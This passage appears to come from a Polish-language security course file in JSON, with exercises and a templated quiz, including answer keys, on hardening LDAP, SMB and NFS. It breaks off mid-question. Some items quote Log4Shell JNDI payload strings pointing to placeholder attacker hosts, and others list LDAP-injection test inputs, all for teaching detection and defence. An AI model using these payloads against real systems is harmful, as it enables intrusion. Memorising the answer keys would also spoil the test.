+      "solution": "(a) Aplikacja widzi hasło użytkownika, brak MFA i SSO, wymaga LDAPS, konta usługowego i ochrony przed pustym hasłem/wstrzyknięciem. (b) Aplikacja nie widzi haseł, dostaje token z rolami, MFA i polityki dostępu w IdP, wylogowanie centralne — zalecane. (a) tylko dla systemów, które nie obsługują OIDC."
+    },
+    {
+      "prompt": "Wolumen NFS w Kubernetes: pod z runAsUser 1000 dostaje Permission denied przy zapisie, katalog na serwerze należy do uid 2001. Jak to naprawić bez no_root_squash i chmod 777?",
+      "hint": "uid/gid.",
+      "solution": "Ustawić runAsUser: 2001 (lub runAsGroup/fsGroup zgodne z grupą katalogu i uprawnieniem g+w), albo zmienić właściciela katalogu eksportu na uid aplikacji; w EFS — Access Point z wymuszonym POSIX uid/gid. Nie: 777, no_root_squash, privileged."
+    },
+    {
+      "prompt": "W logach aplikacji pojawia się wpis z nagłówka User-Agent: ${jndi:ldap://203.0.113.50:1389/a}. Co to jest, kiedy byłoby groźne i co sprawdzić?",
+      "hint": "Log4Shell.",
+      "solution": "Próba CVE-2021-44228: log4j 2.0–2.14.1 z lookupami wykonuje JNDI lookup do serwera atakującego; na starych JDK możliwe zdalne ładowanie klas, na nowszych — deserializacja gadżetów lub wyciek zmiennych (${env:…}). Sprawdzić: wersję log4j-core (≥ 2.17.1), ruch wychodzący LDAP/RMI z serwera (powinien być zablokowany), czy lookup nastąpił (logi zapory/DNS)."
+    },
+    {
+      "prompt": "Stara drukarka wielofunkcyjna skanuje do udziału SMB i działa tylko z SMBv1. Właściciel biznesowy chce włączyć SMBv1 na serwerze plików. Zaproponuj rozwiązanie.",
+      "hint": "Izolacja lub inny kanał.",
+      "solution": "Nie włączać SMBv1 na serwerze plików. Opcje: skan do e-maila/SFTP/FTPS, aktualizacja firmware drukarki (SMB2/3), dedykowany odizolowany serwer pośredni w osobnej VLAN z SMBv1 tylko dla drukarki i przenoszeniem plików dalej, wymiana urządzenia. Udokumentować wyjątek i termin."
+    },
+    {
+      "prompt": "Napisz listę kontroli dla audytu integracji aplikacji z LDAP (8 punktów).",
+      "hint": "Transport, uwierzytelnianie, filtry, uprawnienia, limity, monitoring.",
+      "solution": "1) LDAPS/StartTLS wymagany i weryfikacja certyfikatu. 2) Konto usługowe tylko do odczytu, sekret w menedżerze. 3) Puste hasło odrzucane przed bindem. 4) Filtry z parametrami. 5) sizeLimit/timeLimit/paginacja. 6) Mapowanie grup na role jawne i testowane. 7) Brak anonimowego odczytu po stronie serwera. 8) Monitoring wolumenu zapytań i nieudanych bindów."
+    }
+  ],
+  "quiz": [
+    {
+      "question": "Hasła w ruchu LDAP — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Simple bind przez ldap:// bez TLS",
+        "B": "Filtr sklejony z wejścia",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Sekret w kodzie i nadmiarowe uprawnienia"
+      },
+      "correct": "A",
+      "explanation": "Laboratorium: hasło widoczne.",
+      "code": "Analiza ruchu z serwera aplikacji pokazuje DN i hasła użytkowników."
+    },
+    {
+      "question": "Hasła w ruchu LDAP — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przetestować wejścia *, )(, \\",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Skan sekretów i uprawnienia konta",
+        "D": "Przechwycić port 389"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: hasło widoczne.",
+      "code": "Analiza ruchu z serwera aplikacji pokazuje DN i hasła użytkowników."
+    },
+    {
+      "question": "Hasła w ruchu LDAP — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Menedżer sekretów, konto tylko do odczytu, rotacja",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "Odrzucenie pustego hasła i wyłączenie na serwerze"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: hasło widoczne.",
+      "code": "Analiza ruchu z serwera aplikacji pokazuje DN i hasła użytkowników."
+    },
+    {
+      "question": "Lista wszystkich użytkowników — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Simple bind przez ldap:// bez TLS",
+        "B": "Filtr sklejony z wejścia",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Sekret w kodzie i nadmiarowe uprawnienia"
+      },
+      "correct": "B",
+      "explanation": "Laboratorium: 4 wpisy.",
+      "code": "Wyszukiwarka pracowników zwraca cały katalog po wpisaniu „*”."
+    },
+    {
+      "question": "Lista wszystkich użytkowników — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Skan sekretów i uprawnienia konta",
+        "C": "Przechwycić port 389",
+        "D": "Przetestować wejścia *, )(, \\"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: 4 wpisy.",
+      "code": "Wyszukiwarka pracowników zwraca cały katalog po wpisaniu „*”."
+    },
+    {
+      "question": "Lista wszystkich użytkowników — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "C": "Menedżer sekretów, konto tylko do odczytu, rotacja",
+        "D": "Odrzucenie pustego hasła i wyłączenie na serwerze"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: 4 wpisy.",
+      "code": "Wyszukiwarka pracowników zwraca cały katalog po wpisaniu „*”."
+    },
+    {
+      "question": "Logowanie pustym hasłem — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Sekret w kodzie i nadmiarowe uprawnienia",
+        "B": "Unauthenticated bind traktowany jako sukces",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "B",
+      "explanation": "Laboratorium: OK z pustym.",
+      "code": "Pentester loguje się do panelu jako dowolny użytkownik z pustym hasłem."
+    },
+    {
+      "question": "Logowanie pustym hasłem — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Test logowania z pustym hasłem",
+        "D": "Skan sekretów i uprawnienia konta"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: OK z pustym.",
+      "code": "Pentester loguje się do panelu jako dowolny użytkownik z pustym hasłem."
+    },
+    {
+      "question": "Logowanie pustym hasłem — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "Menedżer sekretów, konto tylko do odczytu, rotacja",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: OK z pustym.",
+      "code": "Pentester loguje się do panelu jako dowolny użytkownik z pustym hasłem."
+    },
+    {
+      "question": "Hasło konta usługowego w repozytorium — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Filtr sklejony z wejścia",
+        "B": "Sekret w kodzie i nadmiarowe uprawnienia",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "B",
+      "explanation": "Najmniejsze uprawnienia.",
+      "code": "W application.properties jest hasło konta svc-app z prawem zapisu w AD."
+    },
+    {
+      "question": "Hasło konta usługowego w repozytorium — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Przechwycić port 389",
+        "D": "Skan sekretów i uprawnienia konta"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Najmniejsze uprawnienia.",
+      "code": "W application.properties jest hasło konta svc-app z prawem zapisu w AD."
+    },
+    {
+      "question": "Hasło konta usługowego w repozytorium — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Menedżer sekretów, konto tylko do odczytu, rotacja",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "Odrzucenie pustego hasła i wyłączenie na serwerze"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Najmniejsze uprawnienia.",
+      "code": "W application.properties jest hasło konta svc-app z prawem zapisu w AD."
+    },
+    {
+      "question": "Anonimowy odczyt katalogu — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Unauthenticated bind traktowany jako sukces",
+        "B": "Filtr sklejony z wejścia",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Włączony anonimowy odczyt"
+      },
+      "correct": "D",
+      "explanation": "Rozpoznanie.",
+      "code": "Z dowolnego hosta można pobrać listę kont i grup bez logowania."
+    },
+    {
+      "question": "Anonimowy odczyt katalogu — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przetestować wejścia *, )(, \\",
+        "B": "ldapsearch -x bez bind",
+        "C": "Przechwycić port 389",
+        "D": "Test logowania z pustym hasłem"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Rozpoznanie.",
+      "code": "Z dowolnego hosta można pobrać listę kont i grup bez logowania."
+    },
+    {
+      "question": "Anonimowy odczyt katalogu — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie anonimowego dostępu",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "Parametry {0} lub LdapEncoder"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Rozpoznanie.",
+      "code": "Z dowolnego hosta można pobrać listę kont i grup bez logowania."
+    },
+    {
+      "question": "Rozpoznanie BloodHound — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Unauthenticated bind traktowany jako sukces",
+        "B": "Simple bind przez ldap:// bez TLS",
+        "C": "Narzędzie rozpoznania AD (SharpHound)",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "C",
+      "explanation": "Detekcja.",
+      "code": "SIEM: konto użytkownika wykonało tysiące zapytań LDAP w kilka minut."
+    },
+    {
+      "question": "Rozpoznanie BloodHound — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Przechwycić port 389",
+        "D": "Profil zapytań konta"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Detekcja.",
+      "code": "SIEM: konto użytkownika wykonało tysiące zapytań LDAP w kilka minut."
+    },
+    {
+      "question": "Rozpoznanie BloodHound — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "Alert na wolumen i typy filtrów, ograniczenie uprawnień odczytu",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Detekcja.",
+      "code": "SIEM: konto użytkownika wykonało tysiące zapytań LDAP w kilka minut."
+    },
+    {
+      "question": "Log4Shell — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Próba wykorzystania CVE-2021-44228",
+        "B": "Unauthenticated bind traktowany jako sukces",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "A",
+      "explanation": "JNDI lookup.",
+      "code": "Logi zawierają ${jndi:ldap://zly.example/a}."
+    },
+    {
+      "question": "Log4Shell — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Wersje log4j i ruch wychodzący LDAP",
+        "D": "Przechwycić port 389"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. JNDI lookup.",
+      "code": "Logi zawierają ${jndi:ldap://zly.example/a}."
+    },
+    {
+      "question": "Log4Shell — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "Aktualizacja log4j, blokada wychodzącego LDAP"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. JNDI lookup.",
+      "code": "Logi zawierają ${jndi:ldap://zly.example/a}."
+    },
+    {
+      "question": "SMBv1 dla drukarki — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Wektor EternalBlue i brak integralności",
+        "B": "Unauthenticated bind traktowany jako sukces",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "A",
+      "explanation": "Laboratorium: SMBv1 odrzucony.",
+      "code": "Na serwerze plików włączono SMBv1, bo stara drukarka skanuje do udziału."
+    },
+    {
+      "question": "SMBv1 dla drukarki — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Get-SmbServerConfiguration",
+        "D": "Przetestować wejścia *, )(, \\"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: SMBv1 odrzucony.",
+      "code": "Na serwerze plików włączono SMBv1, bo stara drukarka skanuje do udziału."
+    },
+    {
+      "question": "SMBv1 dla drukarki — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "B": "Wymiana urządzenia lub skan do SFTP/e-mail; SMBv1 wyłączony",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "Parametry {0} lub LdapEncoder"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: SMBv1 odrzucony.",
+      "code": "Na serwerze plików włączono SMBv1, bo stara drukarka skanuje do udziału."
+    },
+    {
+      "question": "445 w Internecie — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Udział SMB wystawiony publicznie",
+        "B": "Unauthenticated bind traktowany jako sukces",
+        "C": "Filtr sklejony z wejścia",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "A",
+      "explanation": "Nigdy publicznie.",
+      "code": "Skan zewnętrzny pokazuje otwarty port 445 serwera plików."
+    },
+    {
+      "question": "445 w Internecie — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Reguły zapory i NAT",
+        "D": "Test logowania z pustym hasłem"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Nigdy publicznie.",
+      "code": "Skan zewnętrzny pokazuje otwarty port 445 serwera plików."
+    },
+    {
+      "question": "445 w Internecie — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "Parametry {0} lub LdapEncoder",
+        "D": "Zamknięcie, dostęp przez VPN"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Nigdy publicznie.",
+      "code": "Skan zewnętrzny pokazuje otwarty port 445 serwera plików."
+    },
+    {
+      "question": "NTLM relay — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Filtr sklejony z wejścia",
+        "B": "Brak wymogu podpisywania SMB",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "B",
+      "explanation": "Laboratorium: signing required.",
+      "code": "Atakujący przekazuje uwierzytelnienie NTLM do serwera plików."
+    },
+    {
+      "question": "NTLM relay — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Sprawdzić RequireSecuritySignature",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Przechwycić port 389",
+        "D": "Test logowania z pustym hasłem"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: signing required.",
+      "code": "Atakujący przekazuje uwierzytelnienie NTLM do serwera plików."
+    },
+    {
+      "question": "NTLM relay — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "B": "Wymóg podpisywania, wyłączenie NTLM tam, gdzie się da",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "Parametry {0} lub LdapEncoder"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: signing required.",
+      "code": "Atakujący przekazuje uwierzytelnienie NTLM do serwera plików."
+    },
+    {
+      "question": "Ransomware na dyskach sieciowych — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Unauthenticated bind traktowany jako sukces",
+        "B": "Filtr sklejony z wejścia",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Szerokie uprawnienia zapisu i zamapowane dyski"
+      },
+      "correct": "D",
+      "explanation": "Odporność.",
+      "code": "Zaszyfrowane pliki na wszystkich zamapowanych udziałach."
+    },
+    {
+      "question": "Ransomware na dyskach sieciowych — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przetestować wejścia *, )(, \\",
+        "B": "Przechwycić port 389",
+        "C": "Uprawnienia udziałów",
+        "D": "Test logowania z pustym hasłem"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Odporność.",
+      "code": "Zaszyfrowane pliki na wszystkich zamapowanych udziałach."
+    },
+    {
+      "question": "Ransomware na dyskach sieciowych — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "Najmniejsze uprawnienia, kopie niezmienialne, segmentacja",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Odporność.",
+      "code": "Zaszyfrowane pliki na wszystkich zamapowanych udziałach."
+    },
+    {
+      "question": "no_root_squash — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Filtr sklejony z wejścia",
+        "B": "AUTH_SYS ufa uid klienta, root nie jest mapowany",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "B",
+      "explanation": "Laboratorium: AUTH_SYS.",
+      "code": "Użytkownik z własnym laptopem w podsieci odczytał pliki innych przez NFS."
+    },
+    {
+      "question": "no_root_squash — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Przetestować wejścia *, )(, \\",
+        "D": "Sprawdzić /etc/exports"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Laboratorium: AUTH_SYS.",
+      "code": "Użytkownik z własnym laptopem w podsieci odczytał pliki innych przez NFS."
+    },
+    {
+      "question": "no_root_squash — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "root_squash, ograniczenie klientów, NFSv4 z krb5",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Laboratorium: AUTH_SYS.",
+      "code": "Użytkownik z własnym laptopem w podsieci odczytał pliki innych przez NFS."
+    },
+    {
+      "question": "NFS bez szyfrowania między centrami danych — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Filtr sklejony z wejścia",
+        "B": "NFS bez szyfrowania na niezaufanej ścieżce",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "B",
+      "explanation": "Poufność.",
+      "code": "Wolumen NFS montowany przez łącze między lokalizacjami."
+    },
+    {
+      "question": "NFS bez szyfrowania między centrami danych — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przetestować wejścia *, )(, \\",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Przechwycić port 389",
+        "D": "Przechwycić port 2049"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Poufność.",
+      "code": "Wolumen NFS montowany przez łącze między lokalizacjami."
+    },
+    {
+      "question": "NFS bez szyfrowania między centrami danych — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "sec=krb5p lub tunel (WireGuard/IPsec)",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Poufność.",
+      "code": "Wolumen NFS montowany przez łącze między lokalizacjami."
+    },
+    {
+      "question": "Kontener bez dostępu do NFS — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "uid kontenera nie zgadza się z właścicielem na eksporcie",
+        "B": "Simple bind przez ldap:// bez TLS",
+        "C": "Filtr sklejony z wejścia",
+        "D": "Unauthenticated bind traktowany jako sukces"
+      },
+      "correct": "A",
+      "explanation": "uid/gid.",
+      "code": "Pod nie może pisać do wolumenu NFS: Permission denied."
+    },
+    {
+      "question": "Kontener bez dostępu do NFS — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "id w kontenerze i ls -n na serwerze",
+        "B": "Przetestować wejścia *, )(, \\",
+        "C": "Test logowania z pustym hasłem",
+        "D": "Przechwycić port 389"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. uid/gid.",
+      "code": "Pod nie może pisać do wolumenu NFS: Permission denied."
+    },
+    {
+      "question": "Kontener bez dostępu do NFS — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "runAsUser/fsGroup zgodne z eksportem"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. uid/gid.",
+      "code": "Pod nie może pisać do wolumenu NFS: Permission denied."
+    },
+    {
+      "question": "StartTLS opcjonalny — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Unauthenticated bind traktowany jako sukces",
+        "B": "Simple bind przez ldap:// bez TLS",
+        "C": "Usunięcie StartTLS przez pośrednika",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "C",
+      "explanation": "Jak w SMTP.",
+      "code": "Klient LDAP z StartTLS w trybie „jeśli się da” łączył się jawnie w jednej sieci."
+    },
+    {
+      "question": "StartTLS opcjonalny — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Konfiguracja klienta",
+        "C": "Przetestować wejścia *, )(, \\",
+        "D": "Przechwycić port 389"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Jak w SMTP.",
+      "code": "Klient LDAP z StartTLS w trybie „jeśli się da” łączył się jawnie w jednej sieci."
+    },
+    {
+      "question": "StartTLS opcjonalny — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wymóg StartTLS lub LDAPS",
+        "B": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "C": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "D": "Parametry {0} lub LdapEncoder"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Jak w SMTP.",
+      "code": "Klient LDAP z StartTLS w trybie „jeśli się da” łączył się jawnie w jednej sieci."
+    },
+    {
+      "question": "Certyfikat LDAPS niezweryfikowany — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Unauthenticated bind traktowany jako sukces",
+        "B": "Brak weryfikacji — MITM przechwyci hasła",
+        "C": "Simple bind przez ldap:// bez TLS",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "B",
+      "explanation": "Lekcja 07/07.",
+      "code": "Kod używa TrustManagera akceptującego wszystko dla LDAPS."
+    },
+    {
+      "question": "Certyfikat LDAPS niezweryfikowany — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Test logowania z pustym hasłem",
+        "B": "Przechwycić port 389",
+        "C": "Przetestować wejścia *, )(, \\",
+        "D": "Przegląd kodu SSLContext"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lekcja 07/07.",
+      "code": "Kod używa TrustManagera akceptującego wszystko dla LDAPS."
+    },
+    {
+      "question": "Certyfikat LDAPS niezweryfikowany — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "Truststore z CA katalogu",
+        "D": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lekcja 07/07.",
+      "code": "Kod używa TrustManagera akceptującego wszystko dla LDAPS."
+    },
+    {
+      "question": "Wynik bez limitu — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Simple bind przez ldap:// bez TLS",
+        "B": "Brak sizeLimit i paginacji",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Filtr sklejony z wejścia"
+      },
+      "correct": "B",
+      "explanation": "Limity.",
+      "code": "Endpoint wyszukiwania osób zwraca 80 000 wpisów i zabija pamięć."
+    },
+    {
+      "question": "Wynik bez limitu — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Sprawdzić SearchControls",
+        "D": "Przetestować wejścia *, )(, \\"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Limity.",
+      "code": "Endpoint wyszukiwania osób zwraca 80 000 wpisów i zabija pamięć."
+    },
+    {
+      "question": "Wynik bez limitu — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "B": "Parametry {0} lub LdapEncoder",
+        "C": "Odrzucenie pustego hasła i wyłączenie na serwerze",
+        "D": "setCountLimit, Paged Results"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Limity.",
+      "code": "Endpoint wyszukiwania osób zwraca 80 000 wpisów i zabija pamięć."
+    },
+    {
+      "question": "Byli pracownicy wciąż mają dostęp — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Synchronizacja bez stanu konta",
+        "B": "Simple bind przez ldap:// bez TLS",
+        "C": "Filtr sklejony z wejścia",
+        "D": "Unauthenticated bind traktowany jako sukces"
+      },
+      "correct": "A",
+      "explanation": "Cykl życia.",
+      "code": "Aplikacja z lokalną kopią użytkowników LDAP nie wie o wyłączonych kontach."
+    },
+    {
+      "question": "Byli pracownicy wciąż mają dostęp — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przechwycić port 389",
+        "B": "Test logowania z pustym hasłem",
+        "C": "Przetestować wejścia *, )(, \\",
+        "D": "Sprawdzić userAccountControl/nsAccountLock"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Cykl życia.",
+      "code": "Aplikacja z lokalną kopią użytkowników LDAP nie wie o wyłączonych kontach."
+    },
+    {
+      "question": "Byli pracownicy wciąż mają dostęp — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Parametry {0} lub LdapEncoder",
+        "B": "LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego",
+        "C": "Uwierzytelnianie bind przy każdym logowaniu lub OIDC",
+        "D": "Odrzucenie pustego hasła i wyłączenie na serwerze"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Cykl życia.",
+      "code": "Aplikacja z lokalną kopią użytkowników LDAP nie wie o wyłączonych kontach."
+    },
+    {
+      "question": "jcifs w zależnościach — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Biblioteka tylko z SMBv1",
+        "B": "Filtr sklejony z wejścia",
+        "C": "Unauthenticated bind traktowany jako sukces",
+        "D": "Simple bind przez ldap:// bez TLS"
+      },
+      "correct": "A",
+      "explanation": "Klient SMB 2/3.",
+      "code": "Skaner SCA wskazuje jcifs 1.3."
+    },
+    {
+      "question": "jcifs w zależnościach — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Przetestować wejścia *, )(, \\",
